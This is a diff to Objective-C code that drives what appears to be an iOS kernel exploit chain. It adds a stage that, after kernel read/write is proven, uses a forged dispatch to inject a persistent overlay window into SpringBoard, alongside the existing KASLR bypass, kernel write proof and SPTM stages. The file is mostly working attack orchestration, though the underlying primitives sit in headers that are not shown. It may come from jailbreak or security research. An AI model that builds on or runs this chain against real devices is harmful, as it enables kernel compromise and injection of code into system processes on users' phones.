@@ -4,6 +4,8 @@
 #import "krw_private.h"
 #import "krw_util.h"
 #import "offsets.h"
+#import "demo_target.h"
+#import "remotecall/duo_milestone.h"
 
 #import <mach-o/loader.h>
 #import <sys/sysctl.h>
@@ -77,8 +79,9 @@ NSString* ChainStageName(ChainStage stage) {
         case ChainStageKrwInit: return @"2. KRW init (ANE trigger + KASLR)";
         case ChainStageKernelRead: return @"3. Kernel read proof";
         case ChainStageKernelWrite: return @"4. Kernel write proof";
-        case ChainStageSptm: return @"5. SPTM";
-        case ChainStageCleanup: return @"6. Cleanup (krw_deinit)";
+        case ChainStageOverlay: return @"5. Remote overlay proof (SpringBoard)";
+        case ChainStageSptm: return @"6. SPTM";
+        case ChainStageCleanup: return @"7. Cleanup (krw_deinit)";
         default: return @"?";
     }
 }
@@ -93,6 +96,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
         BOOL sessionOK = NO;    // krw_init returned KRWStatusOK
         BOOL readOK = NO;
         BOOL writeOK = NO;
+        BOOL overlayOK = NO;
         BOOL sptmHalted = NO;
         BOOL cleanupOK = NO;
         KRWInfo info = {0};
@@ -112,6 +116,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageSkipped, ChainStageKrwInit, @"no session to initialize");
             emit(ChainEventStageSkipped, ChainStageKernelRead, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageKernelWrite, @"chain halted");
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageCleanup, @"no session was started");
             finish(NO);
@@ -123,6 +128,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageSkipped, ChainStageKrwInit, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageKernelRead, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageKernelWrite, @"chain halted");
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageCleanup, @"no session was started");
             finish(NO);
@@ -143,6 +149,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageFailed, ChainStageKrwInit, [NSString stringWithFormat:@"krw_init failed: %@", err]);
             emit(ChainEventStageSkipped, ChainStageKernelRead, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageKernelWrite, @"chain halted");
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             goto cleanup;
         }
@@ -163,6 +170,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
                  [NSString stringWithFormat:@"read failed or bad magic: magic=%#x status=%d error=%@",
                   magic, r, krw_last_error()]);
             emit(ChainEventStageSkipped, ChainStageKernelWrite, @"chain halted");
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             goto cleanup;
         }
@@ -177,6 +185,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             __builtin_add_overflow(scratchBase, kWriteProofScratchOffset, &scratchBase) ||
             !krw_is_kernel_range(scratchBase, sizeof(uint64_t))) {
             emit(ChainEventStageFailed, ChainStageKernelWrite, @"scratch cell address derivation failed");
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             goto cleanup;
         }
@@ -185,6 +194,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
         if (rr != KRWStatusOK) {
             emit(ChainEventStageFailed, ChainStageKernelWrite,
                  [NSString stringWithFormat:@"scratch read failed: status=%d error=%@", rr, krw_last_error()]);
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             goto cleanup;
         }
@@ -197,6 +207,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageFailed, ChainStageKernelWrite,
                  [NSString stringWithFormat:@"write/readback failed: write=%d read=%d readback=%#llx error=%@",
                   w, rr2, readback, krw_last_error()]);
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             goto cleanup;
         }
@@ -207,6 +218,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
             emit(ChainEventStageFailed, ChainStageKernelWrite,
                  [NSString stringWithFormat:@"restore failed: write=%d read=%d restored=%#llx — cell may hold %#llx; a reboot restores all kernel state",
                   w2, rr3, restored, original]);
+            emit(ChainEventStageSkipped, ChainStageOverlay, @"chain halted");
             emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
             goto cleanup;
         }
@@ -215,7 +227,40 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
              [NSString stringWithFormat:@"wrote %#llx, readback matched, restored original %#llx at %#llx",
               kWriteProofProbe, original, scratchBase]);
 
-        // -- Stage 5: SPTM ----------------------------------------------------
+        // -- Stage 5: Remote overlay proof (RemoteCall into SpringBoard) -----
+        // Must run while the kernel session is still active. The overlay window
+        // is installed inside SpringBoard through a forged dispatch, so it stays
+        // on screen after this app exits — that persistence is the proof of a
+        // kernel write reaching another process's UI. A full reboot is required
+        // before the next run; if worker I/O ends up quarantined after a failed
+        // attempt, that is reported explicitly instead of being hidden.
+        emit(ChainEventStageStarted, ChainStageOverlay, @"resolving SpringBoard target");
+        NSString* rcError = nil;
+        if (!RCDemoResolveTarget(&rcError)) {
+            emit(ChainEventStageFailed, ChainStageOverlay,
+                 [NSString stringWithFormat:@"target resolution failed: %@", rcError ?: @"unknown error"]);
+            emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
+            goto cleanup;
+        }
+        emit(ChainEventLog, ChainStageOverlay, @"SpringBoard resolved; forging dispatch for overlay install");
+        NSError* rcCallError = nil;
+        BOOL rcOK = krw_duo_remote_call(^(NSString* line) {
+            emit(ChainEventLog, ChainStageOverlay, line);
+        }, &rcCallError);
+        if (!rcOK) {
+            NSString* note = rcCallError.localizedDescription ?: @"remote call failed";
+            if (krw_duo_worker_io_quarantined()) {
+                note = [note stringByAppendingString:@" — worker I/O quarantined; reboot the device before the next run"];
+            }
+            emit(ChainEventStageFailed, ChainStageOverlay, note);
+            emit(ChainEventStageSkipped, ChainStageSptm, @"chain halted");
+            goto cleanup;
+        }
+        overlayOK = YES;
+        emit(ChainEventStagePassed, ChainStageOverlay,
+             @"overlay window installed inside SpringBoard — it persists after this app exits");
+
+        // -- Stage 6: SPTM ----------------------------------------------------
         // Reached only with proven kernel R/W. The registry lookup below is
         // this build's real failure path: no SPTM primitive is bound yet.
         const SptmRow* sptmRow = NULL;
@@ -234,7 +279,7 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
         sptmHalted = YES;
 
     cleanup:
-        // -- Stage 6: cleanup -------------------------------------------------
+        // -- Stage 7: cleanup -------------------------------------------------
         if (!initCalled) {
             // Unreachable: every initCalled == NO path above returns early.
             finish(NO);
@@ -248,6 +293,6 @@ void ChainRun(void (^onEvent)(ChainEventKind, ChainStage, NSString*), void (^com
         emit(cleanupOK ? ChainEventStagePassed : ChainEventStageFailed, ChainStageCleanup,
              cleanupOK ? @"teardown complete — kernel state restored"
                        : [NSString stringWithFormat:@"deinit failed: %@", krw_last_error()]);
-        finish(readOK && writeOK && sptmHalted && cleanupOK);
+        finish(readOK && writeOK && overlayOK && sptmHalted && cleanupOK);
     });
 }
